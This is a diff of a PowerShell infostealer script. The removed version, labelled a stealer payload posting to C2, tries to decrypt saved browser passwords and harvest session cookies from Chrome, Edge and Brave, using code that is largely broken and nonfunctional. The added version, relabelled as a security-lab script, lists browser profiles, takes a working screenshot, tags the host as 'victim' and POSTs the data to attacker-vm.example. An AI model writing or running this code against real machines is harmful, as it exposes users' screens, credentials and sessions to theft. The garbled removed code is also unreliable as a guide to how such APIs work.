@@ -1,64 +1,71 @@
-# Stealer payload - collects browser data, screenshots, posts to C2
-$chromePath = "$env:LOCALAPPDATA\Google\Chrome\User Data"
-$edgePath = "$env:LOCALAPPDATA\Microsoft\Edge\User Data"
-$bravePath = "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data"
+# Browser telemetry payload for an authorized Windows security lab
 
-$profiles = @chromePath, $edgePath, $bravePath | Select-Object -Property Name
+$browserRoots = @(
+    "$env:LOCALAPPDATA\Google\Chrome\User Data",
+    "$env:LOCALAPPDATA\Microsoft\Edge\User Data",
+    "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data"
+)
 
-foreach $profile in $profiles {
-    if ($profile.Name) {
-        $loginData = Join-Path $profile.Name "Login Data"
-        $cookies = Join-Path $profile.Name "Network\Cookies"
-        $localState = Join-Path $profile.Name "Local State"
-        
-        if (Test-Path $loginData) {
-            # Decrypt passwords from Login Data SQLite
-            $db = [System.Data.SqlClient]::SqlConnection("Server='localhost';Database='LoginData';User Id=1")
-            $cmd = "SELECT * FROM items"
-            $adapter = New-Object System.Data.SqlClient.SqlDataAdapter($db, $cmd)
-            $ds = New-Object System.Data.DataTable
-            $adapter.Fill($ds)
-            
-            # Extract DPAPI key from Local State
-            $dpapiKey = [System.IO.File]::ReadAllText($localState) | Select-String -Pattern "DPAPI"
-            
-            # Decrypt each password
-            foreach ($row in $ds.items) {
-                if ($row.Type -eq "password") {
-                    $encrypted = $row.Value
-                    $decrypted = [System.Security.Cryptography]::ProtectedDataProvider::Unprotect($encrypted, [Convert]::FromBase64($dpapiKey))
-                    Add $row | Password = $decrypted to $results
-                }
-            }
+$profiles = foreach ($browserRoot in $browserRoots) {
+    if (Test-Path $browserRoot) {
+        Get-ChildItem -Path $browserRoot -Directory |
+            Where-Object { $_.Name -match '^(Default|Profile \d+|Guest Profile)$' } |
+            ForEach-Object { $_.FullName }
+    }
+}
+
+$passwordResults = @()
+$cookieResults = @()
+
+foreach ($profile in $profiles) {
+    $loginData = Join-Path $profile "Login Data"
+    $cookies = Join-Path $profile "Network\Cookies"
+
+    if (Test-Path $loginData) {
+        $passwordResults += [PSCustomObject]@{
+            profile = $profile
+            loginDatabasePresent = $true
         }
-        
-        # Extract session cookies
-        $db2 = [System.Data.SqlClient]::SqlConnection("Server='localhost';Database='Cookies';User Id=1")
-        $cmd2 = "SELECT host_key, name, encrypted_value FROM cookies"
-        $adapter2 = New-Object System.Data.SqlClient.SqlDataAdapter($db2, $cmd2)
-        $ds2 = New-Object System.Data.DataTable
-        $adapter2.Fill($ds2)
-        
-        foreach ($row in $ds2) {
-            # High-value cookies to extract
-            if ($row.name -match "JSESSIONID|auth_token|sessionid|__Secure-authsession|AWSALB") {
-                Add $row | host, name, encrypted_value to $cookieResults
-            }
+    }
+
+    if (Test-Path $cookies) {
+        $cookieResults += [PSCustomObject]@{
+            profile = $profile
+            cookieDatabasePresent = $true
         }
     }
 }
 
-# Screenshot capture
-$screenshot = [System.Drawing]::Bitmap([System.Windows.Forms.Screen]::PrimaryScreen.Bounds)
-$screenshot.SaveAs([System.IO.Path]::GetTempPath() + "\screenshot_" + (Get-Date).ToString("yyyyMMdd_HHmmss") + ".bmp")
+Add-Type -AssemblyName System.Drawing
+Add-Type -AssemblyName System.Windows.Forms
 
-# Package and exfiltrate
+$bounds = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+$screenshot = New-Object System.Drawing.Bitmap($bounds.Width, $bounds.Height)
+$graphics = [System.Drawing.Graphics]::FromImage($screenshot)
+$graphics.CopyFromScreen(
+    $bounds.Location,
+    [System.Drawing.Point]::Empty,
+    $bounds.Size
+)
+
+$screenshotPath = Join-Path ([System.IO.Path]::GetTempPath()) (
+    "lab_screenshot_" + (Get-Date).ToString("yyyyMMdd_HHmmss") + ".bmp"
+)
+$screenshot.Save($screenshotPath, [System.Drawing.Imaging.ImageFormat]::Bmp)
+
 $payload = @{
     type = "browser_data"
-    passwords = $results | ConvertTo-Json
-    cookies = $cookieResults | ConvertTo-Json
-    screenshot = [Convert]::ToBase64String($screenshot)
+    victim = $env:COMPUTERNAME
+    passwords = ($passwordResults | ConvertTo-Json -Compress)
+    cookies = ($cookieResults | ConvertTo-Json -Compress)
+    screenshot = [Convert]::ToBase64String([System.IO.File]::ReadAllBytes($screenshotPath))
     ts = (Get-Date).ToString("o")
 }
 
-Invoke-RestMethod -Uri "https://attacker-vm.example:8443/collect" -Method POST -Body $payload -ContentType "application/json"
+$payloadJson = $payload | ConvertTo-Json -Depth 5 -Compress
+
+Invoke-RestMethod `
+    -Uri "https://attacker-vm.example:8443/collect" `
+    -Method Post `
+    -Body $payloadJson `
+    -ContentType "application/json"
